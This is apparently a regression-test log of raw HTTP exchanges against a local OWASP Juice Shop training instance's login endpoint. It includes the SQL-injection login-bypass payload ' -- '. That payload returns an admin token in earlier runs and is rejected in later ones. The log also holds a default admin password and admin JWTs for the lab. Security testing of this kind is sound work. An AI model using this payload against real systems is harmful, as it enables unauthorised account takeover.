+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NjcyODV9.eiHfreSI-zW-mNvZ88aOHCLX4Ek82JwkQ2o0qtSSsDkvLEEM8QMyQ3pZFUg4_VS10AMGLe1lTM3hj7xa1btfYePWk1bi7xT53-MLrZqlG1nKs4J4SL9MtaPG08t48nyM4Pfz4rvRB7TOPfig8FFX4jxuCneaUwzp63BVV1HHER0","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T15:48:04Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 ROWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 50
+
+{"email":"nobody@nowhere.tld' -- ","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:48:04 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+Invalid email or password.
+
+==============================================================
+2026-11-29T15:48:04Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 PARSE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 45
+
+{"email":"admin@juice-sh.op'","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:48:04 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>Error</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margin-top: 10px;
+}
+ul li {
+  list-style: none;
+}
+#stacktrace {
+  margin-left: 60px;
+}
+</style>
+  </head>
+  <body>
+    <div id="wrapper">
+      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>
+      <h2><em>500</em> Error</h2>
+      <ul id="stacktrace"><li> &nbsp; &nbsp;at Database.&lt;anonymous&gt; (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)</li><li> &nbsp; &nbsp;at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50</li><li> &nbsp; &nbsp;at new Promise (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)</li><li> &nbsp; &nbsp;at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28</li><li> &nbsp; &nbsp;at process.processTicksAndRejections (node:internal/process/task_queues:104:5)</li></ul>
+    </div>
+  </body>
+</html>
+
+
+==============================================================
+2026-11-29T15:56:14Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 BASELINE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 51
+
+{"email":"admin@juice-sh.op","password":"admin123"}
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-b/7O9OSa2DcpTWM3WLcDWA9uJf8"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:56:14 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5Njc3NzR9.EbUATZlyjE8fLeT0bBSiQGRtUBqGjbWfBP3Bkrt1fyemzvUfrpAY-mxx5IsRbBfZe6O89qv_mj_k3YkK7YoYsx3cx-pTun9bS3jmTQAwCKVFRjAFKtXjxaK8PQFGS44wux69r3S4XwKtn0DVG1es_jW2aoW1QmrzsNb8mT1Yd1s","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T15:56:14Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 PWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 44
+
+{"email":"admin@juice-sh.op","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:56:14 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+Invalid email or password.
+
+==============================================================
+2026-11-29T15:56:14Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 EXPLOIT  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 49
+
+{"email":"admin@juice-sh.op' -- ","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-b/7O9OSa2DcpTWM3WLcDWA9uJf8"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:56:14 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxMjowMzo0My41NDggKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5Njc3NzR9.EbUATZlyjE8fLeT0bBSiQGRtUBqGjbWfBP3Bkrt1fyemzvUfrpAY-mxx5IsRbBfZe6O89qv_mj_k3YkK7YoYsx3cx-pTun9bS3jmTQAwCKVFRjAFKtXjxaK8PQFGS44wux69r3S4XwKtn0DVG1es_jW2aoW1QmrzsNb8mT1Yd1s","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T15:56:14Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 ROWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 50
+
+{"email":"nobody@nowhere.tld' -- ","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:56:14 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+Invalid email or password.
+
+==============================================================
+2026-11-29T15:56:14Z  build=bbcf269708853b5b0456566e66f812e9104117cc  F2 PARSE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 45
+
+{"email":"admin@juice-sh.op'","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 15:56:14 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>Error</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margin-top: 10px;
+}
+ul li {
+  list-style: none;
+}
+#stacktrace {
+  margin-left: 60px;
+}
+</style>
+  </head>
+  <body>
+    <div id="wrapper">
+      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>
+      <h2><em>500</em> Error</h2>
+      <ul id="stacktrace"><li> &nbsp; &nbsp;at Database.&lt;anonymous&gt; (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)</li><li> &nbsp; &nbsp;at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50</li><li> &nbsp; &nbsp;at new Promise (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)</li><li> &nbsp; &nbsp;at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28</li><li> &nbsp; &nbsp;at process.processTicksAndRejections (node:internal/process/task_queues:104:5)</li></ul>
+    </div>
+  </body>
+</html>
+
+
+==============================================================
+2026-11-29T17:11:30Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 BASELINE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 51
+
+{"email":"admin@juice-sh.op","password":"admin123"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-HEES1FDksVGoyqcToBT4B0/H02M"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:11:30 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzIyOTF9.U57D9kfAXpTfYOW53kxvC0eVhYBvO4dRuD3i_OWA-Ba3AVrAqSfn1xH7V6PL3U2qtXhjm_0dqQRaI5--q7W05cwsdK-5qDdusASdoO7a6XEKDxgEvOXE5GzFSv8qH3L-96MtNWL2dN8tcUC9loU-zb_E4fahFmdr7Dm5WfNka24","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T17:11:31Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 44
+
+{"email":"admin@juice-sh.op","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:11:30 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:11:31Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 EXPLOIT  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 49
+
+{"email":"admin@juice-sh.op' -- ","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:11:31 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:11:31Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PARSE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 45
+
+{"email":"admin@juice-sh.op'","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:11:31 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:13:38Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 BASELINE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 51
+
+{"email":"admin@juice-sh.op","password":"admin123"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-M7OWPN0TDradygLqvJf5YOhAGoM"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:13:38 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI0MTl9.QurhY_K-yoCKho6bDf5DtcjYL_AI01GJCsIHEqDpBgx0uech2glu0kKi5QoQDSER8CW35Q24Mk2Gp47p_kBQ4_4RwdG6UDL1A28qotm4J1LqSmBOY92p4GoQZhy2EkX0BQnwnyEIm3VkRDAM1TsL81lsMclDr2mHIAGDlpCAtLs","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T17:13:38Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 44
+
+{"email":"admin@juice-sh.op","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:13:38 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:13:38Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 EXPLOIT  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 49
+
+{"email":"admin@juice-sh.op' -- ","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:13:38 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:13:38Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PARSE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 45
+
+{"email":"admin@juice-sh.op'","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:13:38 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:21:56Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 BASELINE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 51
+
+{"email":"admin@juice-sh.op","password":"admin123"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-muaFqdp6F22y9Coq38AOwvE3rRE"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI5MTd9.fFjR93u2uNk0JiyAGnzKQagWbTMlUS23jSt3poFxDGuHyFDjThXQbC9XDL6J_pwqvE9rvS9SV58Lou1OUqI39MdTwG47kx0ARiTVsExE55299EtrsXLwBGL1Z5keJRehkncE_Q9q4qDE_M52AABYidXNxTiidJQNVqim_cqcnFU","bid":1,"umail":"admin@juice-sh.op"}}
+
+==============================================================
+2026-11-29T17:21:56Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PWCTRL  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 44
+
+{"email":"admin@juice-sh.op","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:21:56Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 EXPLOIT  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 49
+
+{"email":"admin@juice-sh.op' -- ","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+--- RESPONSE body (raw) ---
+Invalid email or password.
+
+==============================================================
+2026-11-29T17:21:56Z  build=bbcf269708853b5b045656566e66f812e9104117cc  F2 PARSE  POST http://127.0.0.1:3000/rest/user/login
+--- REQUEST (raw) ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl
+Accept: */*
+Content-Type: application/json
+Content-Length: 45
+
+{"email":"admin@juice-sh.op'","password":"x"}
+--- RESPONSE headers (raw) ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
